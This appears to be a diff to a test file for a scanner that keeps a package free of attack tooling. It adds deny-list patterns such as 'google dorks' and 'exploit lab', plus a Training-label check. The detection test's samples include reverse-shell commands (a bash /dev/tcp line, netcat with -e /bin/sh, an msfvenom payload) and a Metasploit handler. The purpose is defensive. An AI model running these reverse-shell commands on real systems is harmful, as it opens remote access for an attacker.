@@ -30,6 +30,7 @@ const TERMS = [
   /payload (generator|builder|list|cheat ?sheet)|shell generator|filter-evasion|alg:none (forge|poc)/i,
   /pentest/i,
   /whiterabbit/i,
+  /google ?dorks?|\bghdb\b|exploit lab|red team operator/i,
 ];
 
 // Defensive mentions, each explained.
@@ -93,10 +94,15 @@ group("defensive-only: no attack tooling anywhere in the package", () => {
     });
   });
 
+  test("the Training section is labelled for labs and CTFs", () => {
+    const app = readFileSync(join(ROOT, "renderer/app.js"), "utf8");
+    assert.ok(app.includes('["training", "Training labs and CTFs"]'), "Training label");
+  });
+
   test("the terms catch what they should", () => {
     const hit = (s) => TERMS.some((re) => re.test(s));
     for (const s of ["msfvenom -p linux/x64/shell_reverse_tcp", "hashcat -m 0", "Reverse Shell Generator", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
-      "nc -lvnp 4444 -e /bin/sh", "sqlmap -u x", "hydra -l admin", "use exploit/multi/handler", "revshells.com", "pentest", "FROM jimscard/whiterabbit-neo"])
+      "nc -lvnp 4444 -e /bin/sh", "sqlmap -u x", "hydra -l admin", "use exploit/multi/handler", "revshells.com", "pentest", "FROM jimscard/whiterabbit-neo", "Google Dorks", "Exploit Lab", "Red Team Operator"])
       assert.ok(hit(s), s);
     for (const s of ["nmap -sT -sV", "CISA Known Exploited Vulnerabilities", "security headers", "subfinder -d", "port scanner", "brute-force protection"])
       assert.notOk(hit(s), s);
